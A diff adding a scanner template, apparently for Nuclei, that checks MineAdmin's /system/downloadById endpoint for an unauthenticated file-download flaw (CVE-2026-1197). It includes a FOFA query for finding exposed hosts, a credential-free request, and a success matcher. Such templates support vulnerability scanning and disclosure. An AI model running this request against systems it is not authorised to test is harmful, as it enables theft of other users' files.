@@ -1,0 +1,35 @@
+id: mineadmin-downloadbyid-arbitrary-file-download
+
+info:
+  name: MineAdmin 后台管理系统 downloadById 任意文件下载漏洞 (CVE-2026-1197)
+  author: Tjpan
+  severity: high
+  classification:
+    cve-id:
+      - CVE-2026-1197
+    cwe-id:
+      - 200
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+  tags: mineadmin, cve-2026-1197, file-download, idor, unauth
+  metadata:
+    fofa-query: body="MineAdmin"
+    product: MineAdmin 企业级后台管理系统
+    vendor: MineAdmin
+    version: "1.x / 2.x"
+
+http:
+  - raw:
+      - |
+        GET /system/downloadById?id=1 HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Safari/537.36
+        Accept: */*
+        Connection: keep-alive
+
+    # /system/downloadById 仅以自增 id 定位附件且缺少授权校验，未携带任何鉴权凭据
+    # 即可触发文件下载；响应若返回 200 且带 attachment 下载头即证明越权文件下载成立
+    matchers:
+      - type: dsl
+        dsl:
+          - status_code == 200 && contains(all_headers, 'attachment')
